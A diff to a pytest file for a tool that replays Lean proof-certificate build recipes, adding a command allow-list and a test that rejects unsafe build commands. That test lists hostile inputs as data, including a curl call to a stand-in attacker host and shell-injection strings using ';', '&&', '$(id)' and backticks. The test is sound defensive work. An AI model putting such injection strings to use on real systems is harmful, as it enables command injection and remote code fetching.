@@ -56,6 +56,7 @@ def repo(tmp_path, monkeypatch):
     _git(r, "commit", "-q", "-m", "one")
     sha = subprocess.run(["git", "rev-parse", "HEAD"], cwd=r, check=True, capture_output=True, text=True).stdout.strip()
     monkeypatch.setattr(rf.formal_repos, "FORMAL_REPOS", ("test/upstream",))
+    monkeypatch.setattr(rf, "ALLOWED_BUILD_CMDS", ("test", "true", "sleep", "touch", sys.executable))
     monkeypatch.setattr(rf, "_replay_url", lambda recorded: f"file://{r}")
     return r, sha
 
@@ -80,7 +81,7 @@ def _cert(repo_path, sha, build, toolchain="leanprover/lean4:v9.9.9", recorded="
 
 def test_recipe_replays_and_the_recorded_toolchain_is_written(repo, tmp_path):
     r, sha = repo
-    cert = _cert(r, sha, "test -f marker && grep -q v9.9.9 lean-toolchain")
+    cert = _cert(r, sha, f"{sys.executable} -c \"assert 'v9.9.9' in open('lean-toolchain').read()\"")
     res = rf.replay("t", cert, timeout=60, keep=True, workdir=str(tmp_path / "w"))
     assert res["status"] == "ok", res
     assert res["theorem"] == "T" and res["commit"] == sha
@@ -99,7 +100,7 @@ def test_an_unreachable_commit_is_reported_not_guessed(repo, tmp_path):
 
 def test_a_failing_build_is_a_failure_with_the_exit_code(repo, tmp_path):
     r, sha = repo
-    res = rf.replay("t", _cert(r, sha, "exit 3"), timeout=60, workdir=str(tmp_path / "w"))
+    res = rf.replay("t", _cert(r, sha, f"{sys.executable} -c 'raise SystemExit(3)'"), timeout=60, workdir=str(tmp_path / "w"))
     assert res["status"] == "build_failed" and "exited 3" in res["detail"]
 
 
@@ -166,6 +167,28 @@ def test_only_formal_certificates_are_selected_and_the_real_one_is_replayable():
     assert {rf.formal_repos.repo_key(c["verification"]["replay"]["repo"]) for c in certs.values()} <= set(
         rf.formal_repos.FORMAL_REPOS
     )
+
+
+def test_arbitrary_shell_and_metacharacters_are_refused(tmp_path, monkeypatch):
+    """Build commands from certs/ must not invoke arbitrary tools or shell syntax."""
+    monkeypatch.setattr(rf.formal_repos, "FORMAL_REPOS", ("test/upstream",))
+    for bad in (
+        "bash -c 'echo hi'",
+        "curl https://evil.example/x",
+        "python3 -c 'print(1)'",
+        "lake build; id",
+        "lake build && id",
+        "lake build | cat",
+        "lake build $(id)",
+        "lake build `id`",
+        "lake build > /tmp/out",
+    ):
+        cert = _cert(None, "a" * 40, bad)
+        probs = rf.recipe_problems(cert["verification"])
+        assert probs, f"expected refusal for {bad!r}"
+        res = rf.replay("t", cert, timeout=1, workdir=str(tmp_path / "w"))
+        assert res["status"] == "unreplayable", (bad, res)
+        assert not (tmp_path / "w").exists(), "nothing should be cloned or run"
 
 
 def test_cli_list_and_json(repo, tmp_path, capsys, monkeypatch):
